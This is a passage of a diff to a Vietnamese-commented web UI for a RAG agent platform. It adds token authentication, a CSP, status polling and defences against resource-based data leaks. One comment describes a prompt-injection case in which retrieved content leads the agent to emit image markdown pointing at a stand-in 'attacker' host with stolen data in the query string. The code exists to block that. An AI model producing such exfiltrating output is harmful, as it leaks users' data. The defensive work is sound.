@@ -2,6 +2,16 @@
 <html lang="vi">
 <head>
   <meta charset="UTF-8" />
+  <!-- M15: CSP chặn rò dữ liệu qua tài nguyên tự tải (ảnh/media/fetch tới máy chủ ngoài) nếu
+       output agent lọt qua DOMPurify. Chỉ cho phép tài nguyên cùng origin (+ data:/blob: cho ảnh
+       và file zip tải xuống). script-src cần 'unsafe-inline': script chính nằm inline trong file
+       này (test chạy nó bằng node) và còn handler onclick="…" — nhưng HTML của agent đã qua
+       DOMPurify (không còn script / on*). Không có 'unsafe-eval' (vendor không cần eval).
+       frame-ancestors KHÔNG hiệu lực trong thẻ meta (trình duyệt bỏ qua) — muốn chống nhúng
+       iframe thì đặt header Content-Security-Policy / X-Frame-Options ở server/proxy. -->
+  <meta http-equiv="Content-Security-Policy" content="default-src 'self'; script-src 'self' 'unsafe-inline'; style-src 'self' 'unsafe-inline'; img-src 'self' data: blob:; media-src 'self' data:; font-src 'self' data:; connect-src 'self'; object-src 'none'; frame-src 'none'; base-uri 'none'; form-action 'none'">
+  <!-- Link ra ngoài trong output agent không mang theo URL trang (có ?id=<workflow_id>). -->
+  <meta name="referrer" content="same-origin">
   <meta name="viewport" content="width=device-width, initial-scale=1.0" />
   <title>rag-agent-platform · Workflow UI</title>
   <!-- Thư viện vendor đi kèm repo (agent-api/static/vendor/, phiên bản ghi trong tên file)
@@ -848,6 +858,25 @@
       .toast-stack  { left: 12px; right: 12px; bottom: 12px; max-width: none; align-items: stretch; }
     }
 
+    /* ── Hộp nhập API token (agent-api bật AGENT_API_TOKEN → 401) ─── */
+    .token-dialog {
+      position: fixed; inset: 0; z-index: 1000; display: flex; align-items: center; justify-content: center;
+      background: rgba(1, 4, 9, .72); padding: 16px;
+    }
+    .token-box {
+      background: var(--surface); border: 1px solid var(--border); border-radius: 10px;
+      width: 100%; max-width: 420px; padding: 18px; display: flex; flex-direction: column; gap: 10px;
+    }
+    .token-box h3 { font-size: 15px; }
+    .token-box p  { color: var(--muted); font-size: 12px; }
+    .token-box input {
+      background: var(--bg); border: 1px solid var(--border); border-radius: 6px; color: var(--text);
+      padding: 8px 10px; font-family: inherit; font-size: 13px; outline: none;
+    }
+    .token-box input:focus { border-color: var(--accent); }
+    .token-box .token-err  { color: var(--err); }
+    .token-actions { display: flex; gap: 8px; justify-content: flex-end; flex-wrap: wrap; }
+
     /* ── Giảm chuyển động ────────────────────────────────────── */
     /* prefers-reduced-motion: tắt các animation lặp (ring-pulse, blink, spin) và
        transition. !important để thắng cả animation khai báo inline (icon loader). */
@@ -877,6 +906,9 @@
     <span class="blink-dot"></span><span class="poll-text" id="poll-text">Polling…</span>
   </div>
   <button id="copy-btn" class="btn btn-secondary btn-sm" style="display:none" onclick="copyId()">Copy ID</button>
+  <!-- Nhập / đổi / xóa API token của agent-api (lưu sessionStorage, gửi qua header Authorization) -->
+  <button id="token-btn" type="button" class="btn btn-secondary btn-sm" onclick="openTokenDialog()"
+          title="API token của agent-api" aria-label="API token của agent-api">🔑 Token</button>
 </header>
 
 <!-- ── MAIN ──────────────────────────────────────────────────────────── -->
@@ -971,6 +1003,26 @@
      cho trình đọc màn hình mà không cắt ngang (polite); chỉ phần mới thêm được đọc. -->
 <div id="toast-stack" class="toast-stack" role="status" aria-live="polite" aria-atomic="false"></div>
 
+<!-- Hộp nhập API token (askToken). KHÔNG dùng <form>: không bao giờ có đường submit đưa token
+     lên URL; ô nhập không có name. Token chỉ nằm trong sessionStorage của tab này. -->
+<div id="token-dialog" class="token-dialog" role="dialog" aria-modal="true" aria-labelledby="token-title"
+     style="display:none">
+  <div class="token-box">
+    <h3 id="token-title">API token của agent-api</h3>
+    <p id="token-msg"></p>
+    <input id="token-input" type="password" autocomplete="off" spellcheck="false"
+           placeholder="AGENT_API_TOKEN" aria-describedby="token-msg token-note" />
+    <p id="token-err" class="token-err" role="alert" style="display:none"></p>
+    <div class="token-actions">
+      <button type="button" class="btn btn-secondary btn-sm" onclick="clearTokenDialog()">Xóa token</button>
+      <button type="button" class="btn btn-secondary btn-sm" onclick="closeTokenDialog(null)">Hủy</button>
+      <button type="button" class="btn btn-primary btn-sm" onclick="submitTokenDialog()">Lưu</button>
+    </div>
+    <p id="token-note">Token chỉ lưu trong sessionStorage của tab này (mất khi đóng tab) và được gửi
+      qua header Authorization — không nằm trên URL hay log.</p>
+  </div>
+</div>
+
 <!-- ── SVG ICONS ──────────────────────────────────────────────────────── -->
 <svg style="display:none">
   <symbol id="icon-check" viewBox="0 0 24 24" fill="none" stroke="currentColor">
@@ -1015,6 +1067,12 @@ const STEPS = [
 ];
 const POLL_MS     = 2500;
 const POLL_MAX_MS = 30000;   // trần backoff khi poll lỗi tạm thời (xem pollBackoffMs)
+// Khóa sessionStorage giữ API token của agent-api (AGENT_API_TOKEN). sessionStorage: mất khi
+// đóng tab, không chia sẻ giữa các tab; token KHÔNG bao giờ nằm trên URL / console.
+const TOKEN_KEY   = 'agentApiToken';
+// Token gửi trong header HTTP → chỉ ASCII in được, không khoảng trắng (fetch ném TypeError
+// với ký tự ngoài Latin-1 — báo ngay trong hộp nhập thay vì lỗi mạng khó hiểu).
+const TOKEN_RE    = /^[\x21-\x7e]+$/;
 
 // Badge của từng status. 'cancelled' (POST /workflow/{id}/cancel) là trạng thái kết thúc
 // như completed/failed: badge xám, ngừng poll.
@@ -1033,6 +1091,9 @@ const STATUS_MAP = {
 const STEP_ERROR_PREFIX  = '[LỖI';
 // Role có file artifact (khớp ARTIFACT_ROLES của agent-api/artifacts.py)
 const ARTIFACT_ROLES = new Set(['fe', 'mobile', 'be', 'dba', 'devsecops', 'tech_lead', 'da']);
+// File markdown gốc của agent trong thư mục artifact của role (agent-api/artifacts.py) — đã hiện
+// ở sub-tab Output nên không liệt kê / nén lại (roleArtifactFiles).
+const RAW_OUTPUT_FILE = '_output.md';
 // Còn role đã xong mà /artifacts chưa có mục nào (vd. role không sinh file) → thử lại thưa
 const ART_RETRY_MS   = 30000;
 const TOAST_MAX      = 4;      // số toast hiện cùng lúc tối đa — cũ nhất bị bỏ trước
@@ -1086,6 +1147,14 @@ let currentView  = 'empty'; // view đang hiện: 'empty' | 'recent' | 'wf' (sho
 let _artRolesKey = '';     // tập role artifact đã hoàn thành ở lần tải /artifacts gần nhất (shouldLoadArtifacts)
 let _artLoadAt   = 0;      // Date.now() của lần tải /artifacts gần nhất trong lúc workflow chạy
 let _hlObserver  = null;   // IntersectionObserver tô màu code lười (highlightCode)
+// L5: poll nhẹ qua GET /workflow/{id}/status (không có step_outputs) + ETag/If-None-Match.
+let statusApi    = true;   // server có /status — false khi /status 404 mà GET đầy đủ 200 (agent-api cũ)
+let statusEtag   = null;   // ETag của lần /status gần nhất (thế hệ hiện tại)
+let fullStale    = false;  // /status đổi mà tiến độ không đổi → bản đầy đủ có thể cũ (tải khi mở tab)
+let wantFull     = false;  // lượt poll kế tiếp phải GET bản đầy đủ (selectTab khi fullStale)
+let authBlocked  = false;  // poll dừng vì 401 (người dùng chưa nhập token) — "Thử lại ngay" hỏi lại
+let tokenPrompt  = null;   // { promise, resolve } — hộp nhập token đang mở (mọi 401 dùng chung)
+let tokenReturnFocus = null; // phần tử có focus trước khi mở hộp token
 
 /* ────────────────────────────────────────────────────────────────────────
    INIT — pick up workflow_id from URL query string
@@ -1105,12 +1174,111 @@ let _hlObserver  = null;   // IntersectionObserver tô màu code lười (highli
   document.getElementById('wid-input').addEventListener('keydown', e => {
     if (e.key === 'Enter') trackFromInput();
   });
+  document.getElementById('token-input').addEventListener('keydown', e => {
+    if (e.key === 'Enter') submitTokenDialog();
+    else if (e.key === 'Escape') closeTokenDialog(null);
+  });
   document.addEventListener('visibilitychange', onVisibilityChange);
   window.addEventListener('popstate', onPopState);
   // Nút Copy của khối code (output + viewer artifact) — một listener cho cả tab-body vì nội
   // dung bên trong được dựng lại khi đổi tab / có output mới.
   document.getElementById('tab-body').addEventListener('click', onTabBodyClick);
 })();
+
+/* ────────────────────────────────────────────────────────────────────────
+   AUTH — mọi request tới agent-api đi qua apiFetch()
+   ──────────────────────────────────────────────────────────────────────── */
+// agent-api bật AGENT_API_TOKEN → mọi route API (trừ /health và chính trang UI + /ui/static)
+// đòi `Authorization: Bearer <token>`, thiếu/sai → 401. Token rỗng ở server = tắt auth: UI
+// không gửi header khi chưa có token nên vẫn chạy như cũ.
+function getToken() {
+  try { return window.sessionStorage.getItem(TOKEN_KEY) || ''; } catch (e) { return ''; }
+}
+
+function setToken(token) {
+  try {
+    if (token) window.sessionStorage.setItem(TOKEN_KEY, token);
+    else window.sessionStorage.removeItem(TOKEN_KEY);
+  } catch (e) { /* sessionStorage bị chặn (chế độ riêng tư…) — token chỉ sống tới khi tải lại */ }
+}
+
+// fetch() + header Authorization khi đã có token. 401 → mở hộp nhập token (dùng chung một hộp
+// cho mọi request đang chờ) rồi thử lại ĐÚNG MỘT lần với token mới; người dùng bấm Hủy → trả
+// về chính response 401 để nơi gọi xử lý. Đường DUY NHẤT gọi fetch() trong trang.
+async function apiFetch(url, opts = {}, retried = false) {
+  const token   = getToken();
+  const headers = Object.assign({}, opts.headers || {});
+  if (token) headers.Authorization = `Bearer ${token}`;
+  const res = await fetch(url, Object.assign({}, opts, { headers }));
+  if (res.status !== 401 || retried) return res;
+  // Token đã được đổi trong lúc request này bay (vd. request song song vừa hỏi xong) → thử lại luôn.
+  if (getToken() && getToken() !== token) return apiFetch(url, opts, true);
+  const fresh = await askToken(token
+    ? 'agent-api từ chối token hiện tại (401). Nhập lại AGENT_API_TOKEN.'
+    : 'agent-api yêu cầu xác thực (401). Nhập AGENT_API_TOKEN để tiếp tục.');
+  if (!fresh) return res;
+  return apiFetch(url, opts, true);
+}
+
+// Mở hộp nhập token (nếu chưa mở) → Promise<token | null>.
+function askToken(msg) {
+  if (!tokenPrompt) {
+    let resolve;
+    const promise = new Promise(r => { resolve = r; });
+    tokenPrompt = { promise, resolve };
+    tokenReturnFocus = document.activeElement;
+    setText(document.getElementById('token-msg'), msg);
+    document.getElementById('token-err').style.display = 'none';
+    const input = document.getElementById('token-input');
+    input.value = '';
+    document.getElementById('token-dialog').style.display = '';
+    if (input.focus) input.focus();
+  }
+  return tokenPrompt.promise;
+}
+
+// Nút 🔑 Token: đổi / xóa token bất cứ lúc nào; lưu xong thì tải lại view hiện tại.
+function openTokenDialog() {
+  askToken(getToken()
+    ? 'Đã có token cho tab này. Nhập token mới để thay, hoặc Xóa token.'
+    : 'Chưa có token. Chỉ cần khi agent-api đặt AGENT_API_TOKEN.')
+    .then(t => { if (t) refreshAfterTokenChange(); });
+}
+
+function closeTokenDialog(value) {
+  document.getElementById('token-dialog').style.display = 'none';
+  document.getElementById('token-input').value = '';
+  const p = tokenPrompt;
+  tokenPrompt = null;
+  if (tokenReturnFocus && tokenReturnFocus.focus) tokenReturnFocus.focus();
+  tokenReturnFocus = null;
+  if (p) p.resolve(value);
+}
+
+function submitTokenDialog() {
+  const input = document.getElementById('token-input');
+  const token = String(input.value || '').trim();
+  if (!TOKEN_RE.test(token)) {
+    const err = document.getElementById('token-err');
+    err.textContent = token ? 'Token chỉ gồm ký tự ASCII in được, không có khoảng trắng.' : 'Chưa nhập token.';
+    err.style.display = '';
+    return;
+  }
+  setToken(token);
+  closeTokenDialog(token);
+  toast('✓ Đã lưu API token cho tab này.', 'ok');
+}
+
+function clearTokenDialog() {
+  setToken('');
+  closeTokenDialog(null);
+  toast('Đã xóa API token khỏi tab này.', 'info');
+}
+
+function refreshAfterTokenChange() {
+  if (currentView === 'recent') showRecent();
+  else if (currentView === 'wf' && currentId) pollNow();
+}
 
 /* ────────────────────────────────────────────────────────────────────────
    ENTRY POINTS
@@ -1135,6 +1303,9 @@ function trackWorkflow(id, opts = {}) {
   cancelRequested = false;
   _artRolesKey = '';
   _artLoadAt   = 0;
+  statusEtag   = null;   // ETag thuộc workflow cũ
+  fullStale    = false;
+  wantFull     = false;
   pollAbort    = new AbortController();   // stopAll() đã hủy request của lần theo dõi trước
 
   if (opts.push !== false) pushUrl(id);
@@ -1171,23 +1342,8 @@ async function fetchAndUpdate() {
 
   let data;
   try {
-    const res = await fetch(`/workflow/${encodeURIComponent(id)}`, { signal: pollAbort?.signal });
-    if (stale()) return;
-    if (!res.ok) {
-      const j = await res.json().catch(() => null);
-      if (stale()) return;
-      if (res.status === 404) {
-        // Workflow không tồn tại (id sai / đã bị xóa) → lỗi cuối cùng: dừng theo dõi.
-        showError(String((j && j.detail) || res.statusText || 'HTTP 404'));
-        stopAll();
-        return;
-      }
-      const err = new Error(`HTTP ${res.status}`);
-      err.status = res.status;
-      throw err;
-    }
-    data = await res.json();
-    if (stale()) return;
+    data = await fetchWorkflowData(id, stale);
+    if (data === null || stale()) return;   // lỗi thời / 404 / 401 đã xử lý xong
   } catch (e) {
     // Request của lần theo dõi cũ bị hủy (AbortError) hoặc đã lỗi thời → bỏ qua im lặng.
     if (stale() || e.name === 'AbortError') return;
@@ -1200,6 +1356,7 @@ async function fetchAndUpdate() {
 
   // Poll thành công → xóa banner mất kết nối, reset backoff.
   pollFailures = 0;
+  authBlocked  = false;
   hideConnBanner();
 
   // Auto-set active tab to latest completed step on first meaningful load
@@ -1240,6 +1397,95 @@ async function fetchAndUpdate() {
     // Luôn tải lại artifact khi workflow kết thúc
     loadArtifacts(id);
   }
+}
+
+// L5: lấy dữ liệu cho một lượt poll. Đã có bản đầy đủ (lastData) → hỏi GET /workflow/{id}/status
+// (không có step_outputs, vài trăm byte) kèm If-None-Match: 304 = không đổi gì. /status đổi:
+//   • tiến độ đổi (bước mới xong / lỗi, status đổi, kết thúc) → tải bản đầy đủ GET /workflow/{id};
+//   • chỉ trạng thái phụ đổi (hàng đợi, đang hủy, metric…) → gộp vào bản đầy đủ đang có, đánh dấu
+//     fullStale — bản đầy đủ được tải lại khi người dùng mở một tab bước (selectTab).
+// /status 404 → agent-api cũ (chưa có endpoint) HOẶC workflow đã bị xóa: GET đầy đủ phân xử
+// (200 → nhớ statusApi = false, từ đó poll bằng GET đầy đủ như trước; 404 → lỗi cuối cùng).
+// Trả về record để render, hoặc null khi đã xử lý xong (lỗi thời / 404 / 401); ném lỗi khi lỗi
+// tạm thời (5xx, mạng) để fetchAndUpdate backoff.
+async function fetchWorkflowData(id, stale) {
+  const enc    = encodeURIComponent(id);
+  const signal = pollAbort?.signal;
+  let statusMissing = false;
+  if (statusApi && lastData && !wantFull) {
+    const hadEtag = !!statusEtag;
+    const headers = hadEtag ? { 'If-None-Match': statusEtag } : {};
+    const res = await apiFetch(`/workflow/${enc}/status`, { signal, headers });
+    if (stale()) return null;
+    if (res.status === 304) return lastData;
+    if (res.status === 404) {
+      statusMissing = true;
+    } else {
+      if (!res.ok) return handleBadPollResponse(res, stale);
+      const st = await res.json();
+      if (stale()) return null;
+      statusEtag = (res.headers && res.headers.get && res.headers.get('ETag')) || null;
+      if (progressSig(st) === progressSig(lastData)) {
+        // Lần /status đầu tiên sau bản đầy đủ (chưa có ETag) không chứng minh được có gì đổi.
+        if (hadEtag) fullStale = true;
+        return mergeStatus(lastData, st);
+      }
+    }
+  }
+  const res = await apiFetch(`/workflow/${enc}`, { signal });
+  if (stale()) return null;
+  if (!res.ok) return handleBadPollResponse(res, stale);
+  const data = await res.json();
+  if (stale()) return null;
+  if (statusMissing) statusApi = false;
+  wantFull  = false;
+  fullStale = false;
+  return data;
+}
+
+// Bản /status + phần chỉ bản đầy đủ mới có. Trạng thái (status, queue_position, cancel_requested,
+// error…) lấy NGUYÊN từ /status — field vắng mặt nghĩa là null, không giữ giá trị cũ.
+const FULL_ONLY_FIELDS = ['step_outputs', 'artifacts', 'workflow_id', 'project', 'user_input', 'tech_stack', 'created_at'];
+function mergeStatus(full, st) {
+  const out = Object.assign({}, st);
+  for (const k of FULL_ONLY_FIELDS) if (!(k in st) || k === 'step_outputs' || k === 'artifacts') out[k] = full[k];
+  return out;
+}
+
+// Chữ ký tiến độ: đổi → cần bản đầy đủ (output bước mới). Hàm thuần — test bằng node.
+function progressSig(d) {
+  if (!d) return '';
+  const list = v => (Array.isArray(v) ? v.join(',') : String(v == null ? '' : v));
+  return [d.status, list(d.completed_steps), list(d.failed_steps), d.error || '', d.completed_at || ''].join('|');
+}
+
+// Response lỗi của một lượt poll: 404 = workflow không tồn tại (lỗi cuối cùng, dừng theo dõi);
+// 401 = thiếu/sai token và người dùng đã bấm Hủy ở hộp nhập token (apiFetch) → dừng poll,
+// giữ view + banner; còn lại (5xx…) ném để backoff.
+async function handleBadPollResponse(res, stale) {
+  const j = await res.json().catch(() => null);
+  if (stale()) return null;
+  if (res.status === 404) {
+    showError(String((j && j.detail) || res.statusText || 'HTTP 404'));
+    stopAll();
+    return null;
+  }
+  if (res.status === 401) {
+    onAuthRequired();
+    return null;
+  }
+  const err = new Error(`HTTP ${res.status}`);
+  err.status = res.status;
+  throw err;
+}
+
+// Chưa có token hợp lệ: KHÔNG poll lại theo timer (mỗi lượt sẽ bật lại hộp nhập token). "Thử lại
+// ngay" trên banner / lưu token qua nút 🔑 → pollNow() → hỏi token lại nếu vẫn 401.
+function onAuthRequired() {
+  authBlocked = true;
+  const kept = lastData ? 'đang giữ dữ liệu lần cập nhật cuối' : 'chưa tải được dữ liệu workflow';
+  showConnBanner(`agent-api yêu cầu API token (401) — ${kept}. Bấm "Thử lại ngay" hoặc 🔑 Token để nhập token.`);
+  setPollIndicator(false);
 }
 
 // Trong lúc chạy, chỉ tải lại /artifacts khi TẬP role artifact đã hoàn thành thay đổi; nếu
@@ -1602,7 +1848,7 @@ function renderTabBody(data) {
   // nằm trong chữ ký → lựa chọn sub-tab của người dùng được giữ nguyên qua các lần poll.
   // Chữ ký nội dung (không chỉ độ dài): Clarifier regen có thể sinh lại output CÙNG độ dài,
   // hoặc đổi file artifact (tên/kích thước) mà số file giữ nguyên → vẫn phải render lại.
-  const roleArts = (artifactsCache[activeTab] || []).filter(f => !f.filename.startsWith('_'));
+  const roleArts = roleArtifactFiles(activeTab);
   const _bodyKey = [
     activeTab,
     _hasKey ? 1 : 0,
@@ -1764,13 +2010,75 @@ function setupMarkdown() {
       console.warn('Không tải được marked/DOMPurify — output hiển thị dạng text thô.');
       return false;
     }
+    // M15: thiếu addHook (bản DOMPurify lạ) → KHÔNG render HTML: không chặn được tài nguyên
+    // ngoài thì thà hiện text thô (fail closed) còn hơn để ảnh từ máy chủ ngoài tự tải.
+    if (typeof DOMPurify.addHook !== 'function') {
+      console.warn('DOMPurify không có addHook — output hiển thị dạng text thô.');
+      return false;
+    }
     marked.setOptions({ breaks: true, gfm: true });
-    marked.use({ walkTokens: promoteAsciiDiagram });
+    marked.use({ walkTokens: promoteAsciiDiagram, renderer: { image: renderMdImage } });
+    DOMPurify.addHook('afterSanitizeAttributes', stripRemoteResources);
     mdReady = true;
   } catch (e) {
     console.warn('Cấu hình marked lỗi — output hiển thị dạng text thô:', e);
   }
   return mdReady;
+}
+
+/* ── M15: chặn rò dữ liệu qua tài nguyên tự tải ─────────────────────── */
+// Output agent chứa nội dung lấy từ RAG / người dùng → prompt injection có thể khiến agent sinh
+// ![x](https://attacker/?q=<dữ liệu>) hoặc <img src=…>: trình duyệt TỰ tải URL đó khi render =
+// rò dữ liệu không cần người dùng bấm. Hai lớp (thêm CSP img-src/media-src/connect-src 'self'
+// ở <head>): ảnh markdown trỏ ra ngoài → link chữ (chỉ mở khi bấm); hook DOMPurify gỡ mọi thuộc
+// tính tự tải (src/srcset/poster/background/href của phần tử không phải link…) không cùng origin
+// và không phải data:.
+function isLocalResourceUrl(url) {
+  const raw = String(url == null ? '' : url).trim();
+  if (!raw) return true;
+  if (/^data:/i.test(raw)) return true;
+  const here = (window.location && window.location.href) || 'http://localhost/';
+  try {
+    const u = new URL(raw, here);
+    return (u.protocol === 'http:' || u.protocol === 'https:') && u.origin === new URL(here).origin;
+  } catch (e) {
+    return false;
+  }
+}
+
+// Renderer ảnh của marked (11.x: (href, title, text); bản mới hơn: một token). Ảnh cùng origin /
+// data: → false = renderer mặc định của marked. Ảnh ngoài → link chữ, không tự tải.
+function renderMdImage(href, title, text) {
+  if (href && typeof href === 'object') ({ href, title, text } = href);
+  // marked 11 đưa alt ĐÃ escape (&amp;…) → bỏ escape trước khi esc() lại (tránh "&amp;amp;").
+  else text = String(text || '').replace(/&(amp|lt|gt|quot|#39);/g,
+    (m, e) => ({ amp: '&', lt: '<', gt: '>', quot: '"', '#39': "'" })[e]);
+  if (isLocalResourceUrl(href)) return false;
+  const label = `🖼 ${text || 'ảnh ngoài'}`;
+  return `<a href="${esc(href)}" class="md-ext-img" rel="noopener noreferrer nofollow"`
+    + ` title="Ảnh từ máy chủ ngoài — không tự tải">${esc(label)}</a>`;
+}
+
+// Hook afterSanitizeAttributes của DOMPurify (chạy trên mọi phần tử còn lại sau sanitize).
+const RESOURCE_URL_ATTRS = ['src', 'poster', 'background', 'href', 'xlink:href', 'action', 'formaction'];
+function stripRemoteResources(node) {
+  if (!node || typeof node.getAttribute !== 'function') return;
+  const tag = String(node.nodeName || '').toLowerCase();
+  // srcset: danh sách URL (data: cũng chứa dấu phẩy) — output agent không cần ảnh responsive.
+  if (node.hasAttribute('srcset')) node.removeAttribute('srcset');
+  for (const attr of RESOURCE_URL_ATTRS) {
+    if (!node.hasAttribute(attr)) continue;
+    // href của link chỉ được mở khi người dùng bấm → giữ, nhưng không gửi Referer/opener.
+    if (attr === 'href' && (tag === 'a' || tag === 'area')) continue;
+    if (!isLocalResourceUrl(node.getAttribute(attr))) node.removeAttribute(attr);
+  }
+  // CSS inline tải được ảnh: background bằng url(…) tới máy chủ ngoài.
+  const style = node.getAttribute('style');
+  if (style && /url\s*\(|image-set|@import/i.test(style)) node.removeAttribute('style');
+  if ((tag === 'a' || tag === 'area') && node.hasAttribute('href')
+      && !isLocalResourceUrl(node.getAttribute('href'))) {
+    node.setAttribute('rel', 'noopener noreferrer nofollow');
+  }
 }
 
 function renderMarkdown(src) {
@@ -1943,6 +2251,12 @@ function selectTab(role) {
     renderTabBody(lastData);
     revealTabStart();
   }
+  // L5: /status báo có thay đổi ngoài tiến độ (vd. output được sinh lại) từ lần tải bản đầy đủ
+  // gần nhất → mở tab là lúc tải lại bản đầy đủ (không tải mỗi 2.5s).
+  if (fullStale && currentId && pollAbort && !authBlocked) {
+    wantFull = true;
+    pollNow();
+  }
 }
 
 // Đổi tab khi thanh tab đang dính (đã cuộn sâu trong output dài) → cuộn về đầu nội dung tab
@@ -1981,7 +2295,10 @@ async function showRecent() {
   grid.innerHTML = '<span style="color:var(--muted);font-size:12px">Loading…</span>';
 
   try {
-    const res  = await fetch('/workflows');
+    const res  = await apiFetch('/workflows');
+    if (!res.ok) {
+      throw new Error(res.status === 401 ? 'cần API token — bấm 🔑 Token để nhập' : `HTTP ${res.status}`);
+    }
     const data = await res.json();
 
     if (!data.workflows.length) {
@@ -2059,6 +2376,7 @@ function stopAll() {
   pollPaused   = false;
   pollTried    = false;
   pollFailures = 0;
+  authBlocked  = false;
   hideConnBanner();
   stopDur();
   setPollIndicator(false);
@@ -2141,7 +2459,7 @@ async function requestCancel() {
   cancelInFlight = true;
   renderCancelUi();
   try {
-    const res = await fetch(`/workflow/${encodeURIComponent(id)}/cancel`, { method: 'POST' });
+    const res = await apiFetch(`/workflow/${encodeURIComponent(id)}/cancel`, { method: 'POST' });
     if (gen !== pollGen) return;
     if (res.ok) {
       const j = await res.json().catch(() => ({}));
@@ -2152,6 +2470,8 @@ async function requestCancel() {
         : '✓ Đã gửi yêu cầu hủy — workflow sẽ dừng sau bước hiện tại.', 'ok');
     } else if (res.status === 409) {
       toast('Workflow đã kết thúc — không còn gì để hủy.', 'warn');
+    } else if (res.status === 401) {
+      toast('✗ Không hủy được: agent-api yêu cầu API token (bấm 🔑 Token).', 'err');
     } else if (res.status === 404) {
       toast('✗ Không hủy được: agent-api không tìm thấy workflow (hoặc chưa hỗ trợ hủy).', 'err');
     } else {
@@ -2270,7 +2590,7 @@ async function loadArtifacts(wid) {
   if (!wid) return;
   const gen = pollGen;
   try {
-    const res = await fetch(`/workflow/${encodeURIComponent(wid)}/artifacts`, { signal: pollAbort?.signal });
+    const res = await apiFetch(`/workflow/${encodeURIComponent(wid)}/artifacts`, { signal: pollAbort?.signal });
     if (gen !== pollGen || !res.ok) return;
     const data = await res.json();
     // Đã chuyển sang workflow khác trong lúc chờ → không ghi đè cache bằng file của workflow cũ
@@ -2312,7 +2632,6 @@ function renderFileTree(role, files) {
     if (!byDir[dir]) byDir[dir] = [];
     byDir[dir].push(f);
   }
-  const wid = encodeURIComponent(currentId);
   let html = `<div class="art-header">
     <button class="btn btn-secondary btn-sm" onclick="downloadRoleZip('${role}')">⬇ Download All</button>
   </div><div class="file-tree">`;
@@ -2321,7 +2640,6 @@ function renderFileTree(role, files) {
     for (const f of dirFiles) {
       const icon  = getFileIcon(f.filename);
       const fname = f.filename.split('/').pop();
-      const encPath = encodeURIComponent(f.filename);
       // Truyền role/path qua data-* (esc cho ngữ cảnh attribute) thay vì nhét vào chuỗi JS
       // trong onclick — tên file chứa \ hoặc ' không thể thoát khỏi chuỗi JS.
       // Tên file là <button> để bàn phím mở được file: Enter/Space → click nổi lên onclick
@@ -2331,10 +2649,9 @@ function renderFileTree(role, files) {
         <span class="ft-icon" aria-hidden="true">${icon}</span>
         <button type="button" class="ft-name ft-open">${esc(fname)}</button>
         <span class="ft-size">${fmtSize(f.size)}</span>
-        <a class="btn btn-secondary btn-sm ft-dl"
-           href="/workflow/${wid}/artifacts/${role}/${encPath}?download=1"
-           download="${esc(fname)}" aria-label="Tải xuống ${esc(fname)}" title="Tải xuống"
-           onclick="event.stopPropagation()">⬇</a>
+        <button type="button" class="btn btn-secondary btn-sm ft-dl"
+           aria-label="Tải xuống ${esc(fname)}" title="Tải xuống"
+           onclick="event.stopPropagation(); downloadArtifact(this.parentElement.dataset.role, this.parentElement.dataset.path)">⬇</button>
       </div>`;
     }
   }
@@ -2347,7 +2664,7 @@ async function viewArtifact(role, path) {
   try {
     const wid     = encodeURIComponent(currentId);
     const encPath = encodeURIComponent(path);
-    const res = await fetch(`/workflow/${wid}/artifacts/${role}/${encPath}`);
+    const res = await apiFetch(`/workflow/${wid}/artifacts/${encodeURIComponent(role)}/${encPath}`);
     if (!res.ok) return;
     const data = await res.json();
     // Đã đổi workflow hoặc đổi tab trong lúc chờ → không hiện file cũ vào viewer mới
@@ -2359,15 +2676,13 @@ async function viewArtifact(role, path) {
     viewer.dataset.role = role;
     viewer.dataset.path = path;
     const lang    = data.language || 'text';
-    const fname   = path.split('/').pop();
     const escaped = esc(data.content);
     viewer.innerHTML = `
       <div class="art-viewer-header">
         <span class="art-viewer-path">📄 ${esc(path)}</span>
         <button type="button" class="btn btn-secondary btn-sm js-copy-code" aria-label="Sao chép nội dung file">Copy</button>
-        <a class="btn btn-secondary btn-sm"
-           href="/workflow/${wid}/artifacts/${role}/${encPath}?download=1"
-           download="${esc(fname)}">⬇ Download</a>
+        <button type="button" class="btn btn-secondary btn-sm"
+           onclick="downloadArtifact(this.closest('.art-viewer').dataset.role, this.closest('.art-viewer').dataset.path)">⬇ Download</button>
         <button class="btn btn-secondary btn-sm" onclick="closeArtViewer()" aria-label="Đóng">✕</button>
       </div>
       <pre class="art-viewer-body"><code class="language-${esc(lang)}">${escaped}</code></pre>`;
@@ -2422,8 +2737,39 @@ function loadJSZip() {
   return jszipLoading;
 }
 
+// L6: file artifact "thật" của một role — bỏ ĐÚNG _output.md (bản markdown gốc của agent, đã
+// hiện ở sub-tab Output), KHÔNG bỏ mọi tên bắt đầu bằng "_" (__init__.py, _app.tsx, _layout.scss…).
+function roleArtifactFiles(role) {
+  return (artifactsCache[role] || []).filter(f => f && f.filename !== RAW_OUTPUT_FILE);
+}
+
+// Lưu blob thành file tải xuống. Anchor phải nằm trong DOM thì click() mới chắc chắn tải được
+// (Firefox); gỡ anchor ngay, nhưng chỉ thu hồi object URL sau REVOKE_DELAY_MS — revoke sớm (ngay
+// sau click() hoặc khi file lớn / máy chậm) có thể hủy tải trước khi trình duyệt đọc xong blob.
+function saveBlob(blob, filename) {
+  const url = URL.createObjectURL(blob);
+  const a   = document.createElement('a');
+  a.href = url; a.download = filename; a.style.display = 'none';
+  document.body.appendChild(a);
+  a.click();
+  a.remove();
+  setTimeout(() => URL.revokeObjectURL(url), REVOKE_DELAY_MS);
+}
+
+// Tải MỘT file artifact (?download=1) qua apiFetch: link <a href> thường không mang được header
+// Authorization nên sẽ 401 khi agent-api bật token.
+async function downloadArtifact(role, path) {
+  if (!currentId || !role || !path) return;
+  const wid = encodeURIComponent(currentId);
+  try {
+    const res = await apiFetch(`/workflow/${wid}/artifacts/${encodeURIComponent(role)}/${encodeURIComponent(path)}?download=1`);
+    if (!res.ok) { toast(`✗ Không tải được ${path} (HTTP ${res.status}).`, 'err'); return; }
+    saveBlob(await res.blob(), String(path).split('/').pop());
+  } catch (e) { toast(`✗ Không tải được ${path}: ${e.message}`, 'err'); }
+}
+
 async function downloadRoleZip(role) {
-  const files = (artifactsCache[role] || []).filter(f => !f.filename.startsWith('_'));
+  const files = roleArtifactFiles(role);
   const wid   = encodeURIComponent(currentId);   // chốt id: đổi workflow giữa chừng không trộn file
   if (!files.length) { toast('Không có file để tải.', 'warn'); return; }
 
@@ -2438,7 +2784,7 @@ async function downloadRoleZip(role) {
     let missing  = 0;   // file không tải được (404 / mạng) — báo thay vì im lặng bỏ qua
     await Promise.all(files.map(async f => {
       try {
-        const r = await fetch(`/workflow/${wid}/artifacts/${role}/${encodeURIComponent(f.filename)}`);
